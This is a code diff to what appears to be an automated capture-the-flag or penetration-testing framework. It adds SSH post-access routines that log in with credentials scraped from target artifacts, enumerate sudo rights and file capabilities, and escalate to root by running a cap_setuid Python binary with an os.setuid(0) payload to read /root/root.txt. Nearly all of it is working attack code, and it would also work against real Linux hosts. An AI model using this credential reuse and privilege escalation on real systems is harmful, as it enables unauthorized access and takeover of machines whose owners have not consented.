@@ -3,11 +3,17 @@ from __future__ import annotations
 import ftplib
 import io
 import re
+import socket
 from datetime import datetime
 from typing import Any, Dict, List, Optional
 from urllib.error import HTTPError, URLError
 from urllib.parse import urlparse
 from urllib.request import Request, urlopen
+
+try:
+    import paramiko
+except ImportError:  # pragma: no cover - dependency is installed by the updater/venv bootstrap.
+    paramiko = None
 
 
 DEFAULT_FLAG_PATTERN = r"(HTB\{[^}]+\}|FLAG\{[^}]+\})"
@@ -259,6 +265,32 @@ def _extract_ftp_credentials(data: bytes) -> Optional[Dict[str, str]]:
     return None
 
 
+def _parse_credential(value: str) -> Optional[Dict[str, str]]:
+    if ":" not in value:
+        return None
+    username, password = value.split(":", 1)
+    username = username.strip()
+    password = password.strip()
+    if not username or not password:
+        return None
+    return {"username": username, "password": password}
+
+
+def _known_credentials(asset: Dict[str, Any]) -> List[Dict[str, str]]:
+    credentials = []
+    seen = set()
+    for item in asset.get("credentials", []):
+        value = item.get("value") if isinstance(item, dict) else item
+        parsed = _parse_credential(str(value))
+        if not parsed:
+            continue
+        key = (parsed["username"], parsed["password"])
+        if key not in seen:
+            credentials.append(parsed)
+            seen.add(key)
+    return credentials
+
+
 def _candidate_artifact_urls(asset: Dict[str, Any]) -> List[str]:
     base_url = asset.get("base_url")
     urls = list(asset.get("artifact_urls", []))
@@ -338,10 +370,185 @@ def artifact_credential_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]
     return results
 
 
+def _ssh_connect(target: str, username: str, password: str, timeout: int = 8) -> Any:
+    if paramiko is None:
+        raise RuntimeError("paramiko_not_installed")
+
+    client = paramiko.SSHClient()
+    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    client.connect(
+        target,
+        port=22,
+        username=username,
+        password=password,
+        timeout=timeout,
+        banner_timeout=timeout,
+        auth_timeout=timeout,
+        look_for_keys=False,
+        allow_agent=False,
+    )
+    return client
+
+
+def _ssh_run(client: Any, command: str, timeout: int = 12) -> Dict[str, Any]:
+    stdin, stdout, stderr = client.exec_command(command, timeout=timeout)
+    _ = stdin
+    exit_status = stdout.channel.recv_exit_status()
+    out = stdout.read().decode("utf-8", errors="replace")
+    err = stderr.read().decode("utf-8", errors="replace")
+    return {"exit": exit_status, "stdout": out.strip(), "stderr": err.strip(), "command": command}
+
+
+def _read_ssh_flag(client: Any, path: str) -> Optional[str]:
+    result = _ssh_run(client, f"test -r {path!r} && cat {path!r}", timeout=8)
+    if result["exit"] != 0 or not result["stdout"]:
+        return None
+    match = re.search(HEX_FLAG_PATTERN, result["stdout"]) or re.search(DEFAULT_FLAG_PATTERN, result["stdout"])
+    return match.group(0) if match else None
+
+
+def _python_capability_paths(getcap_output: str) -> List[str]:
+    paths = []
+    for line in getcap_output.splitlines():
+        if "cap_setuid" not in line.lower() or "ep" not in line.lower():
+            continue
+        path = line.split("=", 1)[0].strip()
+        if "python" in path.lower():
+            paths.append(path)
+    return paths
+
+
+def _read_root_flag_via_python_cap(client: Any, python_path: str) -> Optional[str]:
+    payload = (
+        "import os,re;"
+        "os.setuid(0);"
+        "data=open('/root/root.txt','r',encoding='utf-8',errors='ignore').read();"
+        "m=re.search(r'(HTB\\\\{[^}]+\\\\}|FLAG\\\\{[^}]+\\\\}|[a-fA-F0-9]{32})',data);"
+        "print(m.group(0) if m else data.strip())"
+    )
+    result = _ssh_run(client, f"{python_path} -c {payload!r}", timeout=8)
+    if result["exit"] != 0 or not result["stdout"]:
+        return None
+    match = re.search(HEX_FLAG_PATTERN, result["stdout"]) or re.search(DEFAULT_FLAG_PATTERN, result["stdout"])
+    return match.group(0) if match else None
+
+
+def ssh_post_access_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
+    target = asset.get("ip")
+    if not target or 22 not in asset.get("open_ports", []):
+        return []
+
+    results: List[Dict[str, Any]] = []
+    credentials = _known_credentials(asset)
+    if not credentials:
+        return results
+
+    last_reason = "ssh_login_not_attempted"
+    for credential in credentials:
+        username = credential["username"]
+        password = credential["password"]
+        client = None
+        try:
+            client = _ssh_connect(target, username, password)
+            whoami = _ssh_run(client, "id; hostname; pwd", timeout=8)
+            results.append(
+                _objective_result(
+                    asset,
+                    "access_proven",
+                    True,
+                    source=f"ssh://{target}/",
+                    evidence=f"ssh_login:{username}",
+                )
+            )
+            results.append(
+                _objective_result(
+                    asset,
+                    "post_access_enumeration",
+                    True,
+                    source=f"ssh://{target}/",
+                    evidence=whoami["stdout"][:500],
+                )
+            )
+
+            for path in ("user.txt", "local.txt", f"/home/{username}/user.txt", f"/home/{username}/local.txt"):
+                evidence = _read_ssh_flag(client, path)
+                if evidence:
+                    results.append(_flag_result(asset, f"ssh://{target}/{path}", evidence))
+                    break
+
+            for path in ("/root/root.txt", "/root/proof.txt"):
+                evidence = _read_ssh_flag(client, path)
+                if evidence:
+                    results.append(_flag_result(asset, f"ssh://{target}{path}", evidence))
+                    return results
+
+            sudo_l = _ssh_run(client, "sudo -n -l 2>/dev/null", timeout=8)
+            if sudo_l["exit"] == 0 and sudo_l["stdout"]:
+                results.append(
+                    _objective_result(
+                        asset,
+                        "privilege_escalation_signal",
+                        True,
+                        source=f"ssh://{target}/sudo",
+                        evidence=sudo_l["stdout"][:1000],
+                    )
+                )
+
+            getcap = _ssh_run(client, "getcap -r / 2>/dev/null", timeout=20)
+            if getcap["stdout"]:
+                results.append(
+                    _objective_result(
+                        asset,
+                        "privilege_escalation_signal",
+                        True,
+                        source=f"ssh://{target}/capabilities",
+                        evidence=getcap["stdout"][:1000],
+                    )
+                )
+            for python_path in _python_capability_paths(getcap["stdout"]):
+                evidence = _read_root_flag_via_python_cap(client, python_path)
+                if evidence:
+                    results.append(
+                        _objective_result(
+                            asset,
+                            "access_proven",
+                            True,
+                            source=f"ssh://{target}/privileged",
+                            evidence=f"root_via_capability:{python_path}",
+                        )
+                    )
+                    results.append(_flag_result(asset, f"ssh://{target}/root/root.txt", evidence))
+                    return results
+
+            return results
+        except (RuntimeError, OSError, socket.timeout) as exc:
+            last_reason = f"ssh_login_failed:{exc}"
+        except Exception as exc:
+            last_reason = f"ssh_post_access_failed:{type(exc).__name__}:{exc}"
+        finally:
+            if client is not None:
+                client.close()
+
+    if not results:
+        results.append(_objective_result(asset, "access_proven", False, source=f"ssh://{target}/", reason=last_reason))
+    return results
+
+
 def run_objectives(assets: List[Dict[str, Any]]) -> List[Dict[str, Any]]:
     results: List[Dict[str, Any]] = []
     for asset in assets:
-        for objective in (artifact_credential_objectives, ftp_objectives, capture_flag_objective, access_objective, cve_objective):
+        artifact_results = artifact_credential_objectives(asset)
+        results.extend(artifact_results)
+        discovered_credentials = [
+            {"value": result.get("evidence"), "source": result.get("source")}
+            for result in artifact_results
+            if result.get("objective_type") == "credential_found" and result.get("success") and result.get("evidence")
+        ]
+        if discovered_credentials:
+            asset = dict(asset)
+            asset["credentials"] = [*asset.get("credentials", []), *discovered_credentials]
+
+        for objective in (ssh_post_access_objectives, ftp_objectives, capture_flag_objective, access_objective, cve_objective):
             result = objective(asset)
             if isinstance(result, list):
                 results.extend(result)
